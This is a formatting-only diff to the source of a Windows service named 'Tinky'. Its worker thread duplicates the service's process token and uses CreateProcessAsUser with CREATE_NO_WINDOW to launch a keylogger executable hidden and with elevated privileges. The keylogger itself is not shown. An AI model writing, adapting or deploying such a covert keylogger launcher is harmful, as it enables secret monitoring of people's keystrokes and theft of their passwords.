@@ -1,9 +1,7 @@
 #include "tinky.h"
 #include <tchar.h>
 
-DWORD WINAPI
-ServiceWorkerThread(LPVOID lpParam)
-{
+DWORD WINAPI ServiceWorkerThread(LPVOID lpParam) {
     (void)lpParam;
     HANDLE hToken = NULL;
     HANDLE hSystemToken = NULL;
@@ -12,18 +10,14 @@ ServiceWorkerThread(LPVOID lpParam)
     PROCESS_INFORMATION process_info;
     TCHAR keyloggerPath[MAX_PATH];
 
-    if (!OpenProcessToken(
-          GetCurrentProcess(), TOKEN_DUPLICATE | TOKEN_QUERY, &hToken)) {
+    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_DUPLICATE | TOKEN_QUERY,
+                          &hToken)) {
         OutputDebugString("Tinky: Failed to open process token");
         return GetLastError();
     }
 
-    if (!DuplicateTokenEx(hToken,
-                          TOKEN_ALL_ACCESS,
-                          NULL,
-                          SecurityImpersonation,
-                          TokenPrimary,
-                          &hSystemToken)) {
+    if (!DuplicateTokenEx(hToken, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation,
+                          TokenPrimary, &hSystemToken)) {
         OutputDebugString("Tinky: Failed to duplicate token");
         CloseHandle(hToken);
         return GetLastError();
@@ -36,7 +30,7 @@ ServiceWorkerThread(LPVOID lpParam)
         return GetLastError();
     }
 
-    TCHAR* lastBackslash = _tcsrchr(keyloggerPath, '\\');
+    TCHAR *lastBackslash = _tcsrchr(keyloggerPath, '\\');
     if (lastBackslash != NULL) {
         _tcscpy_s(lastBackslash + 1,
                   MAX_PATH - (lastBackslash - keyloggerPath + 1),
@@ -47,16 +41,8 @@ ServiceWorkerThread(LPVOID lpParam)
     startup_info.cb = sizeof(startup_info);
     ZeroMemory(&process_info, sizeof(process_info));
 
-    if (!CreateProcessAsUser(hSystemToken,
-                             keyloggerPath,
-                             NULL,
-                             NULL,
-                             NULL,
-                             FALSE,
-                             CREATE_NO_WINDOW,
-                             NULL,
-                             NULL,
-                             &startup_info,
+    if (!CreateProcessAsUser(hSystemToken, keyloggerPath, NULL, NULL, NULL,
+                             FALSE, CREATE_NO_WINDOW, NULL, NULL, &startup_info,
                              &process_info)) {
         OutputDebugString("Tinky: Failed to create process as user");
         CloseHandle(hSystemToken);
@@ -82,14 +68,12 @@ ServiceWorkerThread(LPVOID lpParam)
     return ERROR_SUCCESS;
 }
 
-VOID WINAPI
-ServiceMain(DWORD argc, LPTSTR* argv)
-{
+VOID WINAPI ServiceMain(DWORD argc, LPTSTR *argv) {
     (void)argc;
     (void)argv;
 
     service_status_handle =
-      RegisterServiceCtrlHandler(SERVICE_NAME, ServiceCtrlHandler);
+        RegisterServiceCtrlHandler(SERVICE_NAME, ServiceCtrlHandler);
     if (service_status_handle == NULL) {
         goto EXIT;
     }
@@ -104,7 +88,7 @@ ServiceMain(DWORD argc, LPTSTR* argv)
 
     if (SetServiceStatus(service_status_handle, &service_status) == FALSE) {
         OutputDebugString(
-          "Tinky: ServiceMain: SetServiceStatus returned error");
+            "Tinky: ServiceMain: SetServiceStatus returned error");
     }
 
     service_stop_event = CreateEvent(NULL, TRUE, FALSE, NULL);
@@ -116,7 +100,7 @@ ServiceMain(DWORD argc, LPTSTR* argv)
 
         if (SetServiceStatus(service_status_handle, &service_status) == FALSE) {
             OutputDebugString(
-              "Tinky: ServiceMain: SetServiceStatus returned error");
+                "Tinky: ServiceMain: SetServiceStatus returned error");
         }
         goto EXIT;
     }
@@ -128,7 +112,7 @@ ServiceMain(DWORD argc, LPTSTR* argv)
 
     if (SetServiceStatus(service_status_handle, &service_status) == FALSE) {
         OutputDebugString(
-          "Tinky: ServiceMain: SetServiceStatus returned error");
+            "Tinky: ServiceMain: SetServiceStatus returned error");
     }
 
     HANDLE hThread = CreateThread(NULL, 0, ServiceWorkerThread, NULL, 0, NULL);
@@ -143,7 +127,7 @@ ServiceMain(DWORD argc, LPTSTR* argv)
 
     if (SetServiceStatus(service_status_handle, &service_status) == FALSE) {
         OutputDebugString(
-          "Tinky: ServiceMain: SetServiceStatus returned error");
+            "Tinky: ServiceMain: SetServiceStatus returned error");
     }
 
 EXIT:
